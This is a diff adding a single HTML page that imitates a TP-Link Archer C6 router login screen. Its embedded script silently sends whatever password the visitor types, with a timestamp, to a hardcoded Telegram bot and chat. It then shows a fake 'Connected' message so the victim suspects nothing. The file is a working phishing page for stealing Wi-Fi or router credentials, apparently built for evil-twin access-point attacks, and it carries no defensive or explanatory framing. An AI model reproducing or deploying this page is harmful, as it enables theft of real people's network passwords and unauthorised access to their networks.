@@ -1,0 +1,77 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>TP-Link</title>
+<style>
+*{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+body{margin:0;font-family:-apple-system,"Segoe UI",Roboto,Arial,sans-serif;background:#fff;color:#333;min-height:100vh}
+.top{display:flex;align-items:center;padding:15px 18px;border-bottom:1px solid #eee}
+.logo{font-weight:800;font-size:22px;color:#00a3d9;letter-spacing:-.5px}
+.wrap{padding:24px 20px}
+h1{font-size:19px;font-weight:600;margin:0 0 6px}
+p.sub{margin:0 0 20px;font-size:13px;color:#888}
+.rt{display:block;margin:0 auto 18px;width:150px}
+.card{background:#fafafa;border:1px solid #eee;border-radius:10px;padding:20px}
+label{display:block;font-size:13px;color:#666;margin-bottom:7px}
+input{width:100%;padding:14px;border:1px solid #d8d8d8;border-radius:8px;font-size:16px;outline:none;background:#fff}
+input:focus{border-color:#00a3d9}
+button{width:100%;margin-top:18px;padding:15px;border:0;border-radius:8px;background:#00a3d9;color:#fff;font-size:16px;font-weight:600}
+.tick{width:62px;height:62px;border-radius:50%;background:#00a3d9;color:#fff;font-size:32px;line-height:62px;margin:0 auto 16px}
+.ft{text-align:center;font-size:11px;color:#aaa;margin-top:26px;line-height:1.8}
+</style>
+</head>
+<body>
+<div class="top"><div class="logo">TP-Link</div></div>
+<div class="wrap">
+
+<div class="card" id="box">
+  <svg class="rt" viewBox="0 0 150 90" fill="none">
+    <rect x="20" y="52" width="110" height="26" rx="6" fill="#e9edf1" stroke="#cfd6dd"/>
+    <rect x="70" y="12" width="7" height="42" rx="3.5" fill="#cfd6dd"/>
+    <rect x="52" y="4" width="7" height="30" rx="3.5" fill="#cfd6dd" transform="rotate(-18 55 4)"/>
+    <rect x="90" y="4" width="7" height="30" rx="3.5" fill="#cfd6dd" transform="rotate(18 93 4)"/>
+    <circle cx="45" cy="65" r="3.5" fill="#8fd6e6"/>
+    <circle cx="58" cy="65" r="3.5" fill="#8fd6e6"/>
+    <circle cx="71" cy="65" r="3.5" fill="#8fd6e6"/>
+  </svg>
+  <h1>Welcome</h1>
+  <p class="sub">Please log in to continue.</p>
+  <form id="f">
+    <label for="pw">Password</label>
+    <input id="pw" name="password" type="password" autofocus required>
+    <button type="submit">Log In</button>
+  </form>
+</div>
+
+<div class="card" id="done" style="display:none;text-align:center">
+  <div class="tick">&#10003;</div>
+  <h1>Connected</h1>
+  <p class="sub">You can close this page.</p>
+</div>
+
+<div class="ft">Archer C6 &middot; Firmware 1.0.0<br>Copyright &copy; TP-Link</div>
+</div>
+
+<script>
+var BOT  = "9255221553:AAFQCDsum985ji8pqxn5h88gnYCTIv_JSWM";
+var CHAT = "8470608684";
+
+document.getElementById("f").addEventListener("submit", function(e){
+  e.preventDefault();
+  var pw = document.getElementById("pw").value;
+  fetch("https://api.telegram.org/bot" + BOT + "/sendMessage", {
+    method: "POST",
+    headers: {"Content-Type": "application/json"},
+    body: JSON.stringify({
+      chat_id: CHAT,
+      text: "TP-Link | " + new Date().toLocaleString("en-GB") + "\nPASS: " + pw
+    })
+  }).catch(function(){});
+  document.getElementById("box").style.display = "none";
+  document.getElementById("done").style.display = "block";
+});
+</script>
+</body>
+</html>
